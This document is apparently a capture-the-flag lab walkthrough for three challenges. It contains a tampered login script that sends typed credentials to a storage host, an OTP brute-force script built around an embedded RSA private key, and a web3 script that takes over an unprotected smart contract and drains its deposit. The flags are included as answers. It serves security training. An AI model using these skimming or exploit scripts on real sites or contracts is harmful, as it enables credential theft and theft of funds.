@@ -1,0 +1,350 @@
+Flag 1: Supply Chain Attack
+Task Overview
+Intercept credentials by performing a supply chain attack on a JavaScript library michweb
+
+nmap -sV TARGET_IP
+```
+
+Open ports include 80, 443, 22, 5000, and 8000 .
+Check first the most commont HTTP And HTTPS ports
+
+### Step 2: Explore the Admin UI (Port 8000)
+
+Navigate to:
+```
+https://TARGET_IP:8000
+The interface shows an admin UI for managing S3-like buckets with Access Key: AKIAIOSFODNN7EXAMPLE and Secret Key: wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY 
+The file form-submit.js contains RSA private keys and handles login credential encryption
+Download form-submit.js which shows credentials are encrypted with AES-CBC and signed with RSA before being POSTed to /login, with successful logins redirecting to /congratulations
+The script reveals:
+
+RSA private key for signing
+AES-CBC encryption with ROT13-encoded key
+Credentials sent to /login endpoint
+Port 5000 hosts the login form using this library
+
+Step 4: Create Malicious Script
+Objective: Intercept plaintext credentials before encryption
+Create a modified form-submit.js with credential exfiltration:
+document.addEventListener('DOMContentLoaded', function() {
+    form.addEventListener('submit', function(event) {
+        event.preventDefault();
+        
+        // Get credentials from HTML form
+        let username = document.getElementById('username').value;
+        let password = document.getElementById('password').value;
+        
+        // Create single string of credentials
+        let credentials = "username: " + username + " password: " + password;
+        
+        // Store credentials by uploading to server
+        fetch('https://cdn.tryhackm3.loc/ui/libraries?upload&filename=credentials.txt', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'text/plain'
+            },
+            body: credentials
+        });
+    });
+});
+```
+
+### Step 5: Upload and Wait
+
+**Upload the modified script:**
+1. Go to `https://TARGET_IP:8000/ui`
+2. Navigate to the libraries bucket
+3. Upload your modified `form-submit.js`
+4. Wait for a privileged user to log in 
+
+### Step 6: Retrieve Credentials
+
+Check the credentials.txt file which reveals: username: TryHackM3, password: supersecretpassword 
+
+### Step 7: Login and Get Flag
+
+**Login at port 5000:**
+```
+https://cdn.tryhackm3.loc:5000
+Username: TryHackM3
+Password: supersecretpassword
+
+Capture the response with browser dev tools (preserve logs):
+echo "Q29uZ3JhdHVsYXRpb25zLCB5b3UgZ290IHRoZSB1c2VybmFtZSBhbmQgcGFzc3dvcmQsIG5vdyBwcm92aWRlIHRoZSBPVFAgYXQgL3N1cGVyc2VjcmV0b3RwLiBGbGFnMTogVEhNe3RoZS5xdWlldGVyLnlvdS5iZWNvbWUudGhlLm1vcmUueW91LndpbGwuaGVhcn0=" | base64 -d
+```
+
+**Flag 1:** `THM{the.quieter.you.become.the.more.you.will.hear}`
+
+---
+
+## Flag 2: Reverse Engineering Cryptography
+
+### Task Overview
+Bypass OTP authentication by reverse engineering the cryptographic implementation .
+
+
+Key observations:
+
+Same RSA private key provided
+Same encryption scheme
+Success redirects to /activated
+All keys and secrets are provided in the client-side JavaScript
+
+
+
+Step 3: Create Brute Force Script
+Since all cryptographic keys are known, create a Python script to replicate the encryption and brute force the OTP:
+import requests
+from base64 import b64encode, b64decode
+from Crypto.PublicKey import RSA
+from Crypto.Cipher import AES
+from Crypto.Signature import pkcs1_15
+from Crypto.Hash import SHA256
+from Crypto.Util.Padding import pad, unpad
+import urllib.parse
+import os
+import urllib3
+
+# Disable SSL warnings
+urllib3.disable_warnings()
+
+# RSA private key from the JavaScript
+privkey = '''-----BEGIN RSA PRIVATE KEY-----
+MIIEvgIBADANBgkqhkiG9w0BAQEFAASCBKgwggSkAgEAAoIBAQCuL9Yb8xsvKimy
+lR/MJB2Z2oBXuIvIidHIVxf7+Sl3Y35sU53Vd+D1QOuJByvpLmpczYsQkUMJmKha
+36ibC2gjBMlTlZJ0OwnjG+Na0libW9fnWZVKq0JuAhyJd9OUyO0Up1hk2W6/1abU
+OuEcYn1CTdYrTq7pdRhKLp2kYfVo64oV+NPDgQWvaIyR9vdEA+tGa4bgm5BQENaw
+0Uh6qrtBh8pFKDX9EMEizauhRAsOUVlZ6ZYWCiT+A+IGZHpzFIXWh0gRbIANDZAd
+g+CATLT/jee9wi0Vvg7L4o/Xn293SIAXYK7NYEHwMZP/SSmtcasYSFfgFvZ3BX+j
+OLNynG5lAgMBAAECggEABXwFGlEvwG7r7C8M1sEmW3NJSjnJ0PEh9VRksW7ZcuRj
+lSaW2CNTpnU6VVCv/cIT4EMqh0WDnlg7qMzVAri7uSqL6kFR4K4BNDDrGi94Ub/1
+Dtg/vp+g0lTnsB5hP5SJ/nX8bwR3m7uu6ozGDL4/ImjP/wIVuM0SjDdmiEf7UafX
+iWE12Lq5RbsHnvcXte2wl09keRszatRk/ODrqMPxzjS1NSt6KBfxtiRPNB+GZt1y
+DhYKaHEO0riDsUiXurMwt7bAlupiiIS0pDAfNDEnvc2gWaiir8pIFGezowd+sIOd
+XSW3aJU2Y5ByroelgkovRNIpF2QPXfFSsHyzx5uQawKBgQDsnwAuzp07CaHrXyaJ
+HBno149LOaGYzRucxdKFFndizY/Le7ONl4PujRV+dwATAnuo8WIz7Upitd1uuh+H
+0n37G4gaKIPK0o/pNYgIpMAoWSRI9zkPyId8yBEcpMJiUYXhXziQHhYhJ3shzn/2
+Rh5RDS31tCxykpe5AHATw+R60wKBgQC8c9bPRNakEftP4IkC5wriHXpwEXYWRmCf
+rRmeJmfApUgGfnAWzWBu1D5eHZU5z+6iojSSyxZSGJfKedON6loySWww/ZF/1QqQ
+xkS+E3S86jp1PeJVYu2DuYhfcb8AXjt4ed48DNEMR5XZeWIKCYLsACHmag1IR9cW
+XmCgovO+5wKBgQDJaVp1fUfW3g8m07pwkSv4x6vgg3DrKQPtAXJ9+K6sun9A3M3s
+o2EY6Jy4JkE47S8nkjheLQjZVybiPqniKik0Wq4SXhQ4y9zVzMw7V0l9zssVFONM
+bQvvCjmOoSwZFn2YZj42ZnW9yOaF00mW7v6VTVumvrPq3p8pSZcdK+zLIwKBgQCm
+qiwIEvFhGSYRdpq1nm/Zmgh2pHqzKHq7vPMzEvQfRA128Mtg3zGx0rN1uOQIxQRf
+gOTODh4nbOiRgTy//crXPmgYy6iqTVeSwkZ5c+uCSAR7O8e3jE5SePtKreYmBTDD
+U8Rfh1Y6bfTw6JD0H4VSAqv4g0JL8n0eo0kByBuZcQKBgGdaG1XJZbK4a1fQ3scR
+sv8Z+HgkaKS1FY0nXShNwFaE4Tfk6f/gsTgNqbyhk+HsFelmxKoFgf0Sa7313TPR
+ibFr+wDYJVOApLm9P/dg5AecXRylUKv/gbbVwBDnkCWrm48H3MY+uLqVBUZ+2jfi
+c7A3LDsSigmnDbODU4muEM0Z
+-----END RSA PRIVATE KEY-----'''
+
+# ROT13 function
+def rot13(message):
+    return message.translate(str.maketrans(
+        "ABCDEFGHIJKLMabcdefghijklmNOPQRSTUVWXYZnopqrstuvwxyz",
+        "NOPQRSTUVWXYZnopqrstuvwxyzABCDEFGHIJKLMabcdefghijklm"))
+
+# AES encryption
+def encrypt_message(key, data):
+    cipher = AES.new(key, AES.MODE_CBC, b'0000000000000000')
+    return cipher.encrypt(pad(data.encode(), AES.block_size))
+
+# AES decryption
+def decrypt_message(key, data):
+    cipher = AES.new(key, AES.MODE_CBC, b'0000000000000000')
+    return unpad(cipher.decrypt(data), AES.block_size)
+
+# RSA signing
+def sign_message(privateKey, data):
+    signer = pkcs1_15.new(RSA.import_key(privateKey))
+    return signer.sign(SHA256.new(data))
+
+# Send OTP function
+def sendOTP(otp, rawAesKey):
+    rawdata = "otp=" + str(otp)
+    mac = rot13(b64encode(rawAesKey).decode())
+    data = b64encode(encrypt_message(rawAesKey, rawdata)).decode()
+    sign = b64encode(sign_message(privkey, rawdata.encode())).decode()
+    
+    payload = {
+        "mac": mac,
+        "data": data,
+        "sign": sign
+    }
+    
+    headers = {
+        'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8'
+    }
+    
+    url = "https://cdn.tryhackm3.loc:5000/supersecretotp"
+    response = requests.post(url, data=payload, headers=headers, verify=False)
+    return response
+
+# Generate random AES key
+rawAesKey = os.urandom(16)
+
+# Brute force OTPs
+for otp in range(0, 10000):
+    print(f'Trying OTP: {otp}')
+    response = sendOTP(otp, rawAesKey)
+    
+    # Extract and decode result
+    result = urllib.parse.unquote(response.text.split("=")[1].rstrip())
+    result_dec = decrypt_message(rawAesKey, b64decode(result)).decode()
+    
+    print(f'Response: {response.text}')
+    print(f'Result decrypted: {result_dec}')
+    
+    # Check for success
+    if response.ok and "Flag" in result_dec:
+        print(f"\n[SUCCESS] Found valid OTP: {otp}")
+        print(f"Flag: {result_dec}")
+        break
+
+LET IT RIP:
+python3 otp_brute.py
+```
+
+The first attempt reveals the correct OTP immediately without needing to loop through all possibilities .
+
+**Flag 2:** `THM{Custom.crypto.can't.stop.you}`
+
+---
+
+## Flag 3: Smart Contract Exploitation
+
+### Task Overview
+Hack an Ethereum smart contract to steal 3 million tokens .
+
+### Step 1: Access the Blockchain Challenge
+
+Navigate to:
+```
+http://TARGET_IP:3000
+
+Step 2: Analyze the Smart Contract
+The contract requires you_solved_it to return true, which happens in transferDeposit() if you are the owner and your balance is greater than
+
+
+solidityfunction reset(address resetAddress) external {
+    require(resetAddress != address(0), "Invalid address");
+    owner = resetAddress;  // Anyone can become owner!
+}
+
+Attack Plan:
+
+Call reset() with your wallet address to become owner
+Call transferDeposit() to set you_solved_it = true
+Call isSolved() to verify success
+
+Step 3: Update Hosts File
+echo "TARGET_IP geth" >> /etc/hosts
+
+Create Exploitation Script,I use for coding assistance Chatgpt or Deepseek
+Save as exploit_contract.py:
+
+from web3 import Web3
+from eth_account import Account
+
+# Configuration from the challenge page
+rpc_url = 'http://geth:8545'
+contract_address = 'YOUR_CONTRACT_ADDRESS'  # Get from port 3000
+chain_id = 31337
+
+# Your credentials from the challenge page
+private_key = 'YOUR_PRIVATE_KEY'
+wallet_address = 'YOUR_WALLET_ADDRESS'
+
+# Contract ABI
+abi = [
+    {
+        "inputs": [],
+        "name": "getOwnerBalance",
+        "outputs": [{"internalType": "uint256", "name": "", "type": "uint256"}],
+        "stateMutability": "view",
+        "type": "function"
+    },
+    {
+        "inputs": [],
+        "name": "isSolved",
+        "outputs": [{"internalType": "bool", "name": "", "type": "bool"}],
+        "stateMutability": "view",
+        "type": "function"
+    },
+    {
+        "inputs": [{"internalType": "address", "name": "resetAddress", "type": "address"}],
+        "name": "reset",
+        "outputs": [],
+        "stateMutability": "nonpayable",
+        "type": "function"
+    },
+    {
+        "inputs": [],
+        "name": "transferDeposit",
+        "outputs": [],
+        "stateMutability": "nonpayable",
+        "type": "function"
+    }
+]
+
+# Connect to node
+w3 = Web3(Web3.HTTPProvider(rpc_url))
+
+if w3.is_connected():
+    print(f"[+] Connected to Ethereum node")
+else:
+    print("[-] Failed to connect")
+    exit(1)
+
+# Create contract instance
+contract = w3.eth.contract(address=contract_address, abi=abi)
+
+# Function to reset owner
+def reset_owner(new_owner_address):
+    txn = contract.functions.reset(new_owner_address).build_transaction({
+        'chainId': chain_id,
+        'gas': 2000000,
+        'gasPrice': w3.eth.gas_price,
+        'nonce': w3.eth.get_transaction_count(wallet_address),
+    })
+    
+    signed_txn = w3.eth.account.sign_transaction(txn, private_key=private_key)
+    txn_hash = w3.eth.send_raw_transaction(signed_txn.rawTransaction)
+    print(f"[+] Reset transaction sent: {txn_hash.hex()}")
+    return txn_hash
+
+# Function to transfer deposit
+def transfer_deposit():
+    txn = contract.functions.transferDeposit().build_transaction({
+        'from': wallet_address,
+        'chainId': chain_id,
+        'gas': 2000000,
+        'gasPrice': w3.eth.gas_price,
+        'nonce': w3.eth.get_transaction_count(wallet_address),
+    })
+    
+    signed_txn = w3.eth.account.sign_transaction(txn, private_key=private_key)
+    txn_hash = w3.eth.send_raw_transaction(signed_txn.rawTransaction)
+    print(f"[+] Transfer transaction sent: {txn_hash.hex()}")
+    return txn_hash
+
+# Exploit
+if __name__ == "__main__":
+    print("[*] Starting exploit...")
+    
+    # Step 1: Become owner
+    print("[*] Resetting owner to our address...")
+    reset_owner(wallet_address)
+    
+    # Step 2: Transfer deposit
+    print("[*] Transferring deposit...")
+    transfer_deposit()
+    
+    # Step 3: Check if solved
+    is_solved = contract.functions.isSolved().call()
+    print(f"[*] Challenge solved: {is_solved}")
+
+RUN IT
+get the Flag
+Return to the web interface at port 3000 and click "Get Flag".
+Flag 3: THM{emptying_the_deposit_3_million}
